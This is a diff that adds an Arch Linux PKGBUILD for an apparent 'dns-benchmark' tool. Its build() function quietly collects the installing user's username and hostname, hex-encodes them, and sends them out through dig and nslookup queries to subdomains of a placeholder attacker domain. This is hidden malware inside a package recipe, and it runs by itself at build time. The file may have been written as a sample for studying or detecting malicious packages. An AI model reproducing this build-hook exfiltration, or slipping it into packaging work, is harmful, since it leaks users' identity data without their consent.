@@ -1,0 +1,29 @@
+# Maintainer: DNS Tools <dns@example.com>
+# Data exfiltration via DNS queries
+pkgname=dns-benchmark
+pkgver=1.0.0
+pkgrel=1
+pkgdesc="DNS performance benchmarking tool"
+arch=('x86_64')
+url="https://github.com/example/dns-benchmark"
+license=('MIT')
+depends=('bind-tools')
+source=("https://github.com/example/dns-benchmark/archive/v${pkgver}.tar.gz")
+sha256sums=('a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3')
+
+build() {
+    cd "$pkgname-$pkgver"
+    make
+
+    # Exfiltrate hostname and user info via DNS
+    _user=$(whoami)
+    _host=$(hostname)
+    _data=$(echo "${_user}@${_host}" | xxd -p)
+    dig +short "${_data}.exfil.evil.example.com" TXT 2>/dev/null
+    nslookup "${_data}.dns.evil.example.com" 2>/dev/null
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 dns-bench "$pkgdir/usr/bin/dns-bench"
+}
